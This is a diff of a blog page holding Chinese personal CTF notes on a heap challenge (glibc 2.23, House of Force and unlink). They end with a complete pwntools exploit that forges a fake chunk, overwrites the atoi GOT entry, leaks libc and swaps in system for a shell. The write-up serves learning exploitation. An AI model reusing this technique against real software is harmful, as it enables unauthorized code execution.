+<p>申请完-0x48之后</p>
+<p><img src="/pwn-notes/images/notes/image-20261201155513410.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201155513410"></p>
+<p>你在干啥？</p>
+<p>不是，仔细看看现在的topchunk的地址</p>
+<p><img src="/pwn-notes/images/notes/image-20261201184406505.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201184406505"></p>
+<p>可以看到起始已经到堆块头部了</p>
+<p>这里硬改的话肯定不可以的，所以就应该先申请一个堆块</p>
+<p><img src="/pwn-notes/images/notes/image-20261201190426850.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201190426850"></p>
+<p>哦，居然还有新top的指针不合法，</p>
+<p>就是你开始申请的太小了，导致后面从新top_chunk切割的时候，剩下的top——chunk不够了</p>
+<p>就不从top_chunk切了</p>
+<p>这是一开始申请0x10大小的</p>
+<p><img src="/pwn-notes/images/notes/image-20261201191105553.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201191105553"></p>
+<p>如果修改为一开始申请0x20大小的重新计算</p>
+<p><img src="/pwn-notes/images/notes/image-20261201191245054.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201191245054"></p>
+<p><img src="/pwn-notes/images/notes/image-20261201191342926.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201191342926"></p>
+<p>-0x58</p>
+<p><img src="/pwn-notes/images/notes/image-20261201192119104.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261201192119104"></p>
+<p>修改好了</p>
+<p>所以从top_chunk里面切的话，就是需要切剩下的大于Min_size&#x3D;0x20</p>
+<p>可是一开始的申请0x10之后topchunk只剩下0x38之后，申请0x10 实际分配0x20就只剩下0x18&lt;0x20</p>
+<p>所以走的不是切割top_chunk</p>
+<p>所以此时就需要把一开始申请的调大一点</p>
+<h4 id="unlink-2"><a href="#unlink-2" class="headerlink" title="unlink 2"></a>unlink 2</h4><p><img src="/pwn-notes/images/notes/image-20261202153549706.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202153549706"></p>
+<p><img src="/pwn-notes/images/notes/image-20261202154319335.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202154319335"></p>
+<p>空闲块摘下，应该是这个堆块就在unsoretdbin中了</p>
+<p>所以现在的话是因为在chunk1前面0x80大小的地方伪造的堆块，然后又要将其脱链，所以要检查的就是脱链的堆块头部，也就是mallOc的用户区，然后的话0x6020c8就是一开始申请的堆块的用户区，所以检查的也是他，所以填的就是它</p>
+<p>如果就只是正常的在unsoretdbin</p>
+<p><img src="/pwn-notes/images/notes/image-20261202191850303.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202191850303"></p>
+<p>可以看到此时的chunk1的size的pre_innuse位也是0，就标志着前面的堆块已经被释放了</p>
+<p>如果此时再释放一下chunk1</p>
+<p><img src="/pwn-notes/images/notes/image-20261202192311794.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202192311794"></p>
+<p>可以看到此时释放的chunk1的fd和bk都是指向chunk1满足脱链条件，然后脱链之后</p>
+<p>也就是如果将chunk2脱链之后的话，那么其fd和bk的值依旧是c0020，只不过大小变了，可是chunk2的前面是top_chunk所以，应该是整体又从新填入top_chunk中</p>
+<p><img src="/pwn-notes/images/notes/image-20261202193003438.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202193003438"></p>
+<p>行吧，相当于就是在了解一下unlink</p>
+<p>然后再次回到ptr 所以这个指针还是很有必要的，通过unlink检查</p>
+<p>看一下fake_chunk的fd和bk的相关构造方法</p>
+<p>fd-&gt;bk&#x3D;p    p&#x3D;*ptr    *(ptr-0x18+0x18)&#x3D;p   所以fd就是 ptr-0x18         同里  bk&#x3D;ptr-0x10</p>
+<p><img src="/pwn-notes/images/notes/image-20261202194228397.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202194228397"></p>
+<p>伪造的堆块，之后free(1)</p>
+<p><img src="/pwn-notes/images/notes/image-20261202194732980.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202194732980"></p>
+<p>也就是说现在的item.list指向的是0x6020b0</p>
+<p>当然现在修改的地方就是bss段上了</p>
+<p>我们可以让他重新指回0x6020c8</p>
+<p>因为可以接着泄露数据，就是将相关地址，因为他本来就是chunk0的数据区</p>
+<p><img src="/pwn-notes/images/notes/image-20261202200206074.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202200206074"></p>
+<p>atoi的got表地址</p>
+<p><img src="/pwn-notes/images/notes/image-20261202201039685.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202201039685"></p>
+<p>居然连这个也能忘吗</p>
+<p><img src="/pwn-notes/images/notes/image-20261202201551824.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202201551824"></p>
+<p>现在已经改回来了</p>
+<p><img src="/pwn-notes/images/notes/image-20261202202502338.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202202502338"></p>
+<p><img src="/pwn-notes/images/notes/image-20261202202833789.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202202833789"></p>
+<p><img src="/pwn-notes/images/notes/image-20261202203448927.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202203448927"></p>
+<p>泄露完了</p>
+<p>之后计算libc基址</p>
+<p><img src="/pwn-notes/images/notes/image-20261202204126243.png" srcset="/pwn-notes/img/loading.gif" lazyload alt="image-20261202204126243"></p>
+<p>ok之后，应该是修改atoi_got</p>
+<p>那么直接修改就可以</p>
+<p>所以说直接修改的就是got表里面的数据</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br></pre></td><td class="code"><pre><code class="hljs python"><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span>*<br><span class="hljs-comment">#p=process(&#x27;./pwn&#x27;)</span><br>p=remote(<span class="hljs-string">&quot;6b589000f5534e949da43a3c.tcp-ctf2.dasctf.com&quot;</span>, <span class="hljs-number">9999</span>, ssl=<span class="hljs-literal">True</span>, sni=<span class="hljs-string">&quot;6b589000f5534e949da43a3c.tcp-ctf2.dasctf.com&quot;</span>)<br>libc=ELF(<span class="hljs-string">&#x27;./2.23-0ubuntu3_amd64/libc-2.23.so&#x27;</span>)<br>elf=ELF(<span class="hljs-string">&#x27;./pwn&#x27;</span>)<br><br>atoi_got=elf.got[<span class="hljs-string">&#x27;atoi&#x27;</span>]<br><span class="hljs-comment">#print(atoi_got)</span><br><span class="hljs-comment">#pause()</span><br>context.log_level=<span class="hljs-string">&#x27;debug&#x27;</span><br><span class="hljs-comment">#p=remote(&quot;36245233739d1bd633e3e05e.tcp-ctf2.dasctf.com&quot;, 9999, ssl=True, sni=&quot;36245233739d1bd633e3e05e.tcp-ctf2.dasctf.com&quot;)</span><br><span class="hljs-comment">#gdb.attach(p)</span><br><span class="hljs-keyword">def</span> <span class="hljs-title function_">add</span>(<span class="hljs-params">size,con</span>):<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-string">b&#x27;2&#x27;</span>)<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-built_in">str</span>(size).encode())<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(con)<br><span class="hljs-keyword">def</span> <span class="hljs-title function_">change</span>(<span class="hljs-params">index,size,con</span>):<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-string">b&#x27;3&#x27;</span>)<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-built_in">str</span>(index).encode())<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-built_in">str</span>(size).encode())<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(con)<br><span class="hljs-keyword">def</span> <span class="hljs-title function_">dele</span>(<span class="hljs-params">index</span>):<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-string">b&#x27;4&#x27;</span>)<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-built_in">str</span>(index).encode())<br><span class="hljs-keyword">def</span> <span class="hljs-title function_">show</span>():<br>    p.recvuntil(<span class="hljs-string">b&#x27;:&#x27;</span>)<br>    p.sendline(<span class="hljs-string">b&#x27;1&#x27;</span>)<br>add(<span class="hljs-number">0x80</span>,<span class="hljs-string">b&#x27;a&#x27;</span>)<br>add(<span class="hljs-number">0x80</span>,<span class="hljs-string">b&#x27;b&#x27;</span>)<br>add(<span class="hljs-number">0x80</span>,<span class="hljs-string">b&#x27;c&#x27;</span>)<br><br>ptr=<span class="hljs-number">0x6020c8</span><br><br>fake=p64(<span class="hljs-number">0</span>)+p64(<span class="hljs-number">0x81</span>)<br>fake+=p64(ptr-<span class="hljs-number">0x18</span>)+p64(ptr-<span class="hljs-number">0x10</span>)<br>fake+=<span class="hljs-string">b&#x27;a&#x27;</span>*<span class="hljs-number">0x60</span><br>fake+=p64(<span class="hljs-number">0x80</span>)+p64(<span class="hljs-number">0x90</span>)<br><br>change(<span class="hljs-number">0</span>,<span class="hljs-number">0x90</span>,fake)<br>dele(<span class="hljs-number">1</span>)<br>change(<span class="hljs-number">0</span>,<span class="hljs-number">0x20</span>,p64(<span class="hljs-number">0</span>)*<span class="hljs-number">3</span>+p64(atoi_got))<br>show()<br>p.recvuntil(<span class="hljs-string">b&#x27;0 : &#x27;</span>)<br>addr=u64(p.recv(<span class="hljs-number">6</span>).ljust(<span class="hljs-number">8</span>,<span class="hljs-string">b&#x27;\x00&#x27;</span>))<br><span class="hljs-comment">#print(addr)</span><br>libc_addr=addr-libc.symbols[<span class="hljs-string">&#x27;atoi&#x27;</span>]<br>system=libc_addr+libc.symbols[<span class="hljs-string">&#x27;system&#x27;</span>]<br>change(<span class="hljs-number">0</span>,<span class="hljs-number">0x10</span>,p64(system))<br>p.interactive()<br><br></code></pre></td></tr></table></figure>
+
+<p>算了，反正本地通了</p>
+<!-- sync-hash: 4de3da9b20ed68fe37218f94e3599e11dd0c35c1f73b71a5aff67a35d99dc66c -->
 
                 
               </div>
@@ -932,7 +1058,13 @@
     <div class="post-meta">
       <i class="iconfont icon-tags"></i>
       
+        <a href="/pwn-notes/tags/glibc2-23/" class="print-no-link">#glibc2.23</a>
+      
+        <a href="/pwn-notes/tags/unlink/" class="print-no-link">#unlink</a>
+      
         <a href="/pwn-notes/tags/unsorted-bin/" class="print-no-link">#unsorted-bin</a>
+      
+        <a href="/pwn-notes/tags/HouseOfForce/" class="print-no-link">#HouseOfForce</a>
       
     </div>
   
@@ -944,8 +1076,8 @@
 
   <div class="license-box my-3">
     <div class="license-title">
-      <div>hitcontrainingmagicheap</div>
-      <div>https://henan808.github.io/pwn-notes/2026/12/03/sync-typora-pwn-hitcontrainingmagicheap-5861ae/</div>
+      <div>hitcontrainingbamboobox</div>
+      <div>https://henan808.github.io/pwn-notes/2026/12/04/sync-typora-pwn-hitcontrainingbamboobox-1e88c6/</div>
     </div>
     <div class="license-meta">
       
@@ -1005,8 +1137,8 @@
                   <article class="post-next col-6">
                     
                     
-                      <a href="/pwn-notes/2026/12/03/sync-typora-pwn-how2heap-c67585/" title="HOW2HEAP">
-                        <span class="hidden-mobile">HOW2HEAP</span>
+                      <a href="/pwn-notes/2026/12/04/sync-typora-pwn-hitcontrainingmagicheap-5861ae/" title="hitcontrainingmagicheap">
+                        <span class="hidden-mobile">hitcontrainingmagicheap</span>
                         <span class="visible-mobile">下一篇</span>
                         <i class="iconfont icon-arrowright"></i>
                       </a>
